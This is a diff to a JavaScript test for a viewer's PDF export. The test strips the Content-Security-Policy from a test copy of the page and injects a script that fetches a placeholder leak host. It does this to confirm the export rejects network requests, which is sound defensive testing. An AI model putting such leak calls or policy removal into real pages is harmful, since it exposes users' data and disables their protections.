@@ -102,7 +102,10 @@ async function verifyFailures(browser, docs, outDir) {
   await assert.rejects(exportPdf(browser, '../package', file), /No diagram/);
 
   // Each of these files differs from the real viewer in one way, so only that rule can reject it.
-  const html = fs.readFileSync(DIST_HTML, 'utf8');
+  const built = fs.readFileSync(DIST_HTML, 'utf8');
+  // The page's security policy would stop these scripts first, so remove it to reach the export's own guards.
+  const html = built.replace(/<meta http-equiv="Content-Security-Policy"[^>]*>/, '');
+  assert.notEqual(html, built, 'dist/index.html has no security policy');
   const withScript = (code) => html.replace('</body>', () => `<script>${code}</script></body>`);
   const variants = {
     'a request': [withScript("fetch('https://leak.invalid/x').catch(() => {})"), /requested the network: https:\/\/leak/],
